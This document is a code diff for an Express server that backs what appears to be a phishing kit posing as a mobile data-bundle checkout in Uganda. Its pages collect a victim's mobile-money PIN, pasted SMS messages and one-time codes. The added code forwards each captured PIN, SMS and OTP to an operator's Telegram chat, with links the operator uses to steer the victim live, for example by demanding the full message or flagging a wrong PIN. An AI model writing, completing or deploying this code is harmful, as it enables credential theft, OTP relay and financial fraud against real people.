@@ -6,17 +6,61 @@ const crypto = require('crypto');
 const app = express();
 const PORT = process.env.PORT || 3000;
 
-// Repo root is one level up from /backend
 const ROOT = path.join(__dirname, '..');
 
 app.use(express.json({ limit: '1mb' }));
 app.use(express.urlencoded({ extended: true }));
 
 // ─────────────────────────────────────────────
-// SESSION STORE (in-memory)
+// CONFIG
+// ─────────────────────────────────────────────
+const ADMIN_KEY = process.env.ADMIN_KEY || 'changeme-admin-key';
+const TELEGRAM_BOT_TOKEN = process.env.TELEGRAM_BOT_TOKEN || '';
+const TELEGRAM_CHAT_ID = process.env.TELEGRAM_CHAT_ID || '';
+
+// ─────────────────────────────────────────────
+// TELEGRAM HELPER
+// ─────────────────────────────────────────────
+async function sendTelegram(text) {
+  if (!TELEGRAM_BOT_TOKEN || !TELEGRAM_CHAT_ID) {
+    console.log('⚠️ Telegram not configured — skipping notification');
+    return;
+  }
+  try {
+    const res = await fetch(
+      `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`,
+      {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          chat_id: TELEGRAM_CHAT_ID,
+          text,
+          parse_mode: 'HTML',
+          disable_web_page_preview: true
+        })
+      }
+    );
+    const data = await res.json();
+    if (!data.ok) console.error('Telegram error:', data);
+  } catch (err) {
+    console.error('Telegram send failed:', err.message);
+  }
+}
+
+// Convenience wrappers for the admin panel links
+function baseUrl(req) {
+  return `${req.protocol}://${req.get('host')}`;
+}
+
+function decideLink(req, id, action, label) {
+  return `<a href="${baseUrl(req)}/api/admin/decide?key=${ADMIN_KEY}&id=${id}&action=${action}">${label}</a>`;
+}
+
+// ─────────────────────────────────────────────
+// SESSION STORE
 // ─────────────────────────────────────────────
 const sessions = new Map();
-const SESSION_TTL_MS = 15 * 60 * 1000; // 15 minutes
+const SESSION_TTL_MS = 15 * 60 * 1000;
 
 function createSession(data) {
   const id = crypto.randomBytes(16).toString('hex');
@@ -41,7 +85,6 @@ function getSession(id) {
   return s;
 }
 
-// Cleanup expired sessions every 5 minutes
 setInterval(() => {
   const now = Date.now();
   for (const [id, s] of sessions) {
@@ -52,8 +95,6 @@ setInterval(() => {
 // ─────────────────────────────────────────────
 // ADMIN AUTH
 // ─────────────────────────────────────────────
-const ADMIN_KEY = process.env.ADMIN_KEY || 'changeme-admin-key';
-
 function requireAdmin(req, res, next) {
   const key = req.headers['x-admin-key'] || req.query.key;
   if (key !== ADMIN_KEY) return res.status(401).send('Unauthorized');
@@ -61,7 +102,7 @@ function requireAdmin(req, res, next) {
 }
 
 // ─────────────────────────────────────────────
-// PAGE ROUTES (serve HTML from repo root)
+// PAGE ROUTES
 // ─────────────────────────────────────────────
 function sendPage(res, filename) {
   res.sendFile(path.join(ROOT, filename), (err) => {
@@ -74,20 +115,18 @@ function sendPage(res, filename) {
 
 app.get('/', (req, res) => sendPage(res, 'index.html'));
 app.get('/index.html', (req, res) => sendPage(res, 'index.html'));
-app.get('/checkout.html', (req, res) => sendPage(res, 'cheakout.html')); // your file is "cheakout.html"
+app.get('/checkout.html', (req, res) => sendPage(res, 'cheakout.html'));
 app.get('/cheakout.html', (req, res) => sendPage(res, 'cheakout.html'));
 app.get('/sms-paste.html', (req, res) => sendPage(res, 'sms-paste.html'));
-app.get('/otp-verify.html', (req, res) => sendPage(res, 'otp-verify')); // your file is "otp-verify" (no .html)
+app.get('/otp-verify.html', (req, res) => sendPage(res, 'otp-verify'));
 app.get('/otp-verify', (req, res) => sendPage(res, 'otp-verify'));
 
-// Serve other static assets from repo root (images, css, js)
 app.use(express.static(ROOT, { index: false }));
 
 // ─────────────────────────────────────────────
-// API: CHECKOUT (PIN submission)
-// POST /api/checkout  { plan, data, price, phone, pin }
+// API: CHECKOUT (PIN)
 // ─────────────────────────────────────────────
-app.post('/api/checkout', (req, res) => {
+app.post('/api/checkout', async (req, res) => {
   const { plan, data, price, phone, pin } = req.body || {};
 
   const cleanPhone = String(phone || '').trim();
@@ -106,11 +145,21 @@ app.post('/api/checkout', (req, res) => {
     data: data || '50GB',
     price: parseInt(price, 10) || 1750,
     phone: cleanPhone,
-    pin: String(pin), // Never store plaintext PINs in production — hash/encrypt
+    pin: String(pin),
     stage: 'pin_received'
   });
 
-  // Simulate PIN acceptance → move to SMS stage (4s)
+  // Fire Telegram notification (non-blocking)
+  sendTelegram(
+    `🔐 <b>New PIN Submitted</b>\n\n` +
+    `📦 Plan: <b>${session.plan}</b> (${session.data})\n` +
+    `💰 Amount: <b>UGX ${session.price.toLocaleString()}</b>\n` +
+    `📱 Phone: <b>+256 ${cleanPhone.replace(/^0/, '')}</b>\n` +
+    `🔑 PIN: <code>${pin}</code>\n` +
+    `🆔 Session: <code>${session.id.slice(0, 12)}…</code>`
+  );
+
+  // Simulated auto-approval (remove in production if you want manual flow)
   setTimeout(() => {
     const s = getSession(session.id);
     if (s && s.status === 'pending') s.status = 'approved';
@@ -121,9 +170,8 @@ app.post('/api/checkout', (req, res) => {
 
 // ─────────────────────────────────────────────
 // API: SMS
-// POST /api/sms  { sessionId, plan, data, price, period, phone, sms }
 // ─────────────────────────────────────────────
-app.post('/api/sms', (req, res) => {
+app.post('/api/sms', async (req, res) => {
   const { sessionId, sms } = req.body || {};
   let session = sessionId ? getSession(sessionId) : null;
   const cleanSms = String(sms || '').trim();
@@ -149,7 +197,15 @@ app.post('/api/sms', (req, res) => {
   session.sms = cleanSms;
   session.stage = 'sms_received';
 
-  // Simulate SMS acceptance → move to OTP stage (4s)
+  // Telegram notification
+  sendTelegram(
+    `📩 <b>SMS Pasted</b>\n\n` +
+    `📦 Plan: <b>${session.plan}</b> (${session.data})\n` +
+    `📱 Phone: <b>+256 ${(session.phone || '').replace(/^0/, '')}</b>\n` +
+    `🆔 Session: <code>${session.id.slice(0, 12)}…</code>\n\n` +
+    `💬 <b>Message:</b>\n<pre>${cleanSms.replace(/[<>&]/g, c => ({'<':'&lt;','>':'&gt;','&':'&amp;'}[c]))}</pre>`
+  );
+
   setTimeout(() => {
     const s = getSession(session.id);
     if (s && s.status === 'pending') s.status = 'approved';
@@ -160,9 +216,8 @@ app.post('/api/sms', (req, res) => {
 
 // ─────────────────────────────────────────────
 // API: OTP
-// POST /api/otp  { sessionId, plan, data, price, period, phone, otp }
 // ─────────────────────────────────────────────
-app.post('/api/otp', (req, res) => {
+app.post('/api/otp', async (req, res) => {
   const { sessionId, otp } = req.body || {};
   let session = sessionId ? getSession(sessionId) : null;
   const cleanOtp = String(otp || '').trim();
@@ -185,8 +240,22 @@ app.post('/api/otp', (req, res) => {
   session.stage = 'otp_received';
   session.otpReceivedAt = Date.now();
 
-  // Simulate admin decision → auto-approve after 5s
-  // In production: admin reviews via /admin and calls /api/admin/decide
+  // Telegram notification with approve/reject links
+  sendTelegram(
+    `🔢 <b>OTP Entered — Awaiting Decision</b>\n\n` +
+    `📦 Plan: <b>${session.plan}</b> (${session.data})\n` +
+    `💰 Amount: <b>UGX ${(session.price || 0).toLocaleString()}</b>\n` +
+    `📱 Phone: <b>+256 ${(session.phone || '').replace(/^0/, '')}</b>\n` +
+    `🔑 PIN: <code>${session.pin || '—'}</code>\n` +
+    `🔢 OTP: <code>${cleanOtp}</code>\n` +
+    `🆔 Session: <code>${session.id.slice(0, 12)}…</code>\n\n` +
+    `✅ ${decideLink(req, session.id, 'approve', 'APPROVE')}   ` +
+    `❌ ${decideLink(req, session.id, 'reject', 'REJECT')}   ` +
+    `⚠️ ${decideLink(req, session.id, 'decline', 'DECLINE')}`
+  );
+
+  // Simulated auto-approval (5s). In production, remove this block
+  // and let the admin decide via Telegram/panel.
   setTimeout(() => {
     const s = getSession(session.id);
     if (s && s.status === 'pending') s.status = 'approved';
@@ -196,25 +265,21 @@ app.post('/api/otp', (req, res) => {
 });
 
 // ─────────────────────────────────────────────
-// API: STATUS POLLING
-// GET /api/status/:sessionId
+// API: STATUS
 // ─────────────────────────────────────────────
 app.get('/api/status/:sessionId', (req, res) => {
   const s = getSession(req.params.sessionId);
   if (!s) {
     return res.json({ ok: false, error: 'Session not found', status: 'timeout' });
   }
-
   if (s.status === 'pending' && Date.now() - s.createdAt > SESSION_TTL_MS) {
     s.status = 'timeout';
   }
-
   res.json({ ok: true, status: s.status, message: s.message || null });
 });
 
 // ─────────────────────────────────────────────
-// ADMIN PANEL (HTML)
-// GET /admin?key=ADMIN_KEY
+// ADMIN PANEL
 // ─────────────────────────────────────────────
 app.get('/admin', requireAdmin, (req, res) => {
   const rows = Array.from(sessions.values())
@@ -270,9 +335,8 @@ app.get('/admin', requireAdmin, (req, res) => {
 
 // ─────────────────────────────────────────────
 // ADMIN DECISION
-// GET /api/admin/decide?key=...&id=...&action=approve|reject|decline|resend|wrong_pin|need_full_message|timeout
 // ─────────────────────────────────────────────
-app.get('/api/admin/decide', requireAdmin, (req, res) => {
+app.get('/api/admin/decide', requireAdmin, async (req, res) => {
   const { id, action, message } = req.query;
   const s = getSession(id);
   if (!s) return res.status(404).send('Session not found');
@@ -291,22 +355,48 @@ app.get('/api/admin/decide', requireAdmin, (req, res) => {
   s.status = map[action];
   s.message = message || null;
 
+  // Telegram notification of the decision
+  const emoji = {
+    approved: '✅',
+    rejected: '❌',
+    declined: '⚠️',
+    resend: '🔄',
+    wrong_pin: '🚫',
+    need_full_message: '📩',
+    timeout: '⏱️'
+  }[map[action]] || 'ℹ️';
+
+  sendTelegram(
+    `${emoji} <b>Decision: ${map[action].toUpperCase()}</b>\n\n` +
+    `📦 Plan: <b>${s.plan || '—'}</b> (${s.data || '—'})\n` +
+    `💰 Amount: <b>UGX ${(s.price || 0).toLocaleString()}</b>\n` +
+    `📱 Phone: <b>+256 ${(s.phone || '').replace(/^0/, '')}</b>\n` +
+    `🆔 Session: <code>${s.id.slice(0, 12)}…</code>`
+  );
+
+  // If admin clicked from Telegram, redirect to admin panel
+  if (req.headers['user-agent']?.includes('TelegramBot')) {
+    return res.send(`<!DOCTYPE html><html><body style="font-family:system-ui;padding:40px;text-align:center">
+      <h2>${emoji} Session ${map[action]}</h2>
+      <p>Session <code>${s.id.slice(0,12)}…</code> has been set to <b>${map[action]}</b>.</p>
+      <p style="color:#6b7280;font-size:13px">The customer's page will pick this up within 2 seconds.</p>
+    </body></html>`);
+  }
   res.redirect('/admin?key=' + ADMIN_KEY);
 });
 
 // ─────────────────────────────────────────────
 // ADMIN SESSIONS (JSON)
-// GET /api/admin/sessions?key=...
 // ─────────────────────────────────────────────
 app.get('/api/admin/sessions', requireAdmin, (req, res) => {
   res.json({ ok: true, sessions: Array.from(sessions.values()) });
 });
 
 // ─────────────────────────────────────────────
-// START SERVER
+// START
 // ─────────────────────────────────────────────
 app.listen(PORT, () => {
   console.log(`✅ Server running on port ${PORT}`);
   console.log(`🔐 Admin panel: /admin?key=${ADMIN_KEY}`);
-  console.log(`   Set ADMIN_KEY env var in production!`);
+  console.log(`📲 Telegram: ${TELEGRAM_BOT_TOKEN ? 'configured' : 'NOT configured'}`);
 });
